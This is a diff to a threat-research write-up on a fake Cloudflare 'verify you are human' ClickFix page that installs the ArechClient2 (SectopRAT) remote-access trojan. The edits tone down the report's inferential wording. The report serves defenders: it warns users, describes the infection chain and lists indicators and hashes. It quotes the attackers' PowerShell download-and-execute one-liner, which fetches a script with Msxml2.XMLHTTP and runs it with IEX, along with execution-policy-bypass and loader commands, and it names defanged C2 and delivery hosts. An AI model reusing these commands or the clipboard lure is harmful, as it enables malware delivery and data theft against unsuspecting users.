@@ -6,7 +6,7 @@ tags: [clickfix, arechclient2, sectoprat, rat, stealer, autoit, dll-sideloading,
 
 # Fake Cloudflare "Verify You Are Human" ClickFix Page Delivers ArechClient2
 
-**TL;DR:** A web page on `lambardianviews[.]com` imitates a Cloudflare "verify you are human" check and tells the visitor to press **Win+R, Ctrl+V, Enter**. The page has quietly copied a PowerShell command to the clipboard, disguised as a "Cloudflare security check (Ray ID: …)". Running it downloads and executes a one-line script that pulls an MSI, which drops a renamed copy of the legitimate **AutoIt3** interpreter and runs a malicious AutoIt script. ANY.RUN identifies the final payload as **ArechClient2** (also known as SectopRAT), a remote-access trojan and stealer, which opens a hidden headless Chrome and connects to a hard-coded C2 at `185.121.233[.]13`. The delivery domain and the C2 were both live during the 27 November 2026 run, and none of the dropped files is on VirusTotal.
+**TL;DR:** A web page on `lambardianviews[.]com` imitates a Cloudflare "verify you are human" check and tells the visitor to press **Win+R, Ctrl+V, Enter**. The page has already copied a PowerShell command to the clipboard; the text shown for it is "Cloudflare security check (Ray ID: …)". Running it downloads and executes a one-line script that pulls an MSI, which drops a renamed copy of the legitimate **AutoIt3** interpreter and runs a malicious AutoIt script. ANY.RUN identifies the final payload as **ArechClient2** (also known as SectopRAT), a remote-access trojan and stealer, which opens a hidden headless Chrome and connects to a hard-coded C2 at `185.121.233[.]13`. The delivery domain and the C2 were both live during the 27 November 2026 run, and none of the dropped files is on VirusTotal.
 
 > ⚠️ **No real Cloudflare, Google or Windows check ever asks you to press Win+R and paste something.** That is always malware (a "ClickFix" lure).
 
@@ -16,7 +16,7 @@ tags: [clickfix, arechclient2, sectoprat, rat, stealer, autoit, dll-sideloading,
 
 | | |
 |---|---|
-| **Lure** | `lambardianviews[.]com` — fake Cloudflare "Additional verification required" page |
+| **Lure** | `lambardianviews[.]com` — page imitating Cloudflare's "Additional verification required" check |
 | **Technique** | ClickFix (clipboard → Win+R → PowerShell), MSI drop, AutoIt loader, DLL/payload unpacking |
 | **First stage** | `hxxps://lambardianviews[.]com/s` — PowerShell script fetched by `Msxml2.XMLHTTP` and run with `IEX` |
 | **Payload download** | `hxxps://lambardianviews[.]com/p1` — 1 MB MSI (`patch.msi`) |
@@ -38,7 +38,7 @@ tags: [clickfix, arechclient2, sectoprat, rat, stealer, autoit, dll-sideloading,
 <summary>Text version of the chain</summary>
 
 ```
-lambardianviews[.]com/                      fake Cloudflare "verify you are human" page
+lambardianviews[.]com/                      page imitating Cloudflare "verify you are human"
   └─ clipboard: powershell … Msxml2.XMLHTTP GET /s … IEX
        └─ Win+R  →  Ctrl+V  →  Enter        (victim pastes and runs it)
             └─ GET hxxps://lambardianviews[.]com/s        first-stage PowerShell (1 KB)
@@ -48,7 +48,7 @@ lambardianviews[.]com/                      fake Cloudflare "verify you are huma
                  │    └─ %LOCALAPPDATA%\Rookie_Hover\
                  │         ├─ Pave046.exe                  renamed AutoIt3 interpreter
                  │         ├─ DepartManager.dat            malicious AutoIt script
-                 │         └─ engine.data                  packed payload (assessed)
+                 │         └─ engine.data                  not analysed
                  │              └─ Pave046.exe DepartManager.dat
                  │                   ├─ chrome.exe --headless --no-sandbox   (ArechClient2)
                  │                   │    └─ C2  185.121.233[.]13:443
@@ -62,14 +62,14 @@ lambardianviews[.]com/                      fake Cloudflare "verify you are huma
 
 ### 1. The lure (ClickFix)
 
-`lambardianviews[.]com` serves a page whose title is "Just a moment…", copying Cloudflare's interstitial. It then shows an **"Additional verification required"** panel with a fake Ray ID (`949b32c259dd18b0`) and step-by-step instructions:
+`lambardianviews[.]com` serves a page whose title is "Just a moment…", copying Cloudflare's interstitial. It then shows an **"Additional verification required"** panel showing a "Ray ID" (`949b32c259dd18b0`) and step-by-step instructions:
 
 > 1. Press & hold the Windows Key ⊞ + **R**.
 > 2. In the verification window, press **Ctrl + V**.
 > 3. Press **Enter** on your keyboard to finish.
 
 ![ANY.RUN: the fake Cloudflare "Additional verification required" ClickFix page on lambardianviews.com](images/lambardianviews-01-clickfix-lure.png)
-*Figure 1: The ClickFix lure. The page has already copied a PowerShell command to the clipboard; the "Verification prompt" field shows it disguised as a "Cloudflare security check (Ray ID: 949b32c259dd18b0)". Win+R opens the Run box, Ctrl+V pastes the command, Enter runs it.*
+*Figure 1: The ClickFix lure. The page has already copied a PowerShell command to the clipboard; the "Verification prompt" field shows it as "Cloudflare security check (Ray ID: 949b32c259dd18b0)". Win+R opens the Run box, Ctrl+V pastes the command, Enter runs it.*
 
 ANY.RUN's network threat log flags the page with **"ET MALWARE Observed ClickFix Powershell Delivery Page Inbound"**.
 
@@ -87,7 +87,7 @@ powershell -wi mi "$x=New-Object -COM Msxml2.XMLHTTP;
 
 ### 3. First stage and payload download
 
-The `/s` script (1 KB) downloads the payload from **`/p1`** (1 MB) and writes a dropper, `%TEMP%\edgeupd.ps1` — named to look like an Edge update. That script runs:
+The `/s` script (1 KB) downloads the payload from **`/p1`** (1 MB) and writes a dropper, `%TEMP%\edgeupd.ps1`. That script runs:
 
 ```
 powershell -nop -ep bypass -f %TEMP%\edgeupd.ps1
@@ -115,7 +115,7 @@ cmd /c start Pave046.exe DepartManager.dat
 
 `Pave046.exe` is **not** malware on its own — it is the legitimate **AutoIt3 interpreter**. VirusTotal lists it as `AutoIt v3 Script` (product name AutoIt v3, original name `AutoIt3.exe`), detected by only 1/68. The same file has been seen under many random names (`Forest095.exe`, `SceneUpdate.exe`, `TeachHelper.exe`, `ProgramDataRuntimePilotSettle079.exe`), so **the filename is a weak indicator** — the campaign renames the interpreter each time.
 
-The malicious logic is in **`DepartManager.dat`**, the AutoIt script passed to it, which is not on VirusTotal. `engine.data` (also unknown to VirusTotal) is assessed to be the packed payload the script unpacks. The MSI also drops decoy developer files (Visual Studio DLLs, MinGW tools such as `llvm-nm.exe`) to look like genuine software.
+The malicious logic is in **`DepartManager.dat`**, the AutoIt script passed to it, which is not on VirusTotal. `engine.data` (also unknown to VirusTotal) was not analysed. The MSI also drops developer files (Visual Studio DLLs, MinGW tools such as `llvm-nm.exe`).
 
 ### 5. The payload: ArechClient2 (SectopRAT)
 
@@ -179,7 +179,7 @@ The domain was registered on **6 November 2026** (NiceNIC, Cloudflare nameserver
 | `patch.msi` (1 MB) | SHA-256 `89c28e7059e25d1e8cf5789d037f02e30da682ad7e7827482205353be39d2917` | Malicious (dropper); not on VirusTotal |
 | `cab1.cab` | SHA-256 `9f14eaca921a75e44daeab2dcf7b9c3c82b3f2a20e66424b5c6992c6960ef75f` | MSI cabinet; not on VirusTotal |
 | `DepartManager.dat` (28 KB) | MD5 `39593e5f17f12e398b39d768c374c277` | **Malicious** AutoIt script; not on VirusTotal |
-| `engine.data` (452 KB) | MD5 `470d24b15aad15579430abcf3569a9e7` | Packed payload (assessed); not on VirusTotal |
+| `engine.data` (452 KB) | MD5 `470d24b15aad15579430abcf3569a9e7` | Dropped with the script; not analysed; not on VirusTotal |
 | `Pave046.exe` (1 MB) | SHA-256 `5d69a932a077fee044b193c28e84564143f5c7e51079ab48e88fef74ab0b77b7`<br>MD5 `80cdd5f19d704a001589976bae277bab` | **Legitimate** AutoIt3 interpreter; abused as loader. Do not block by hash alone |
 
 ### Host
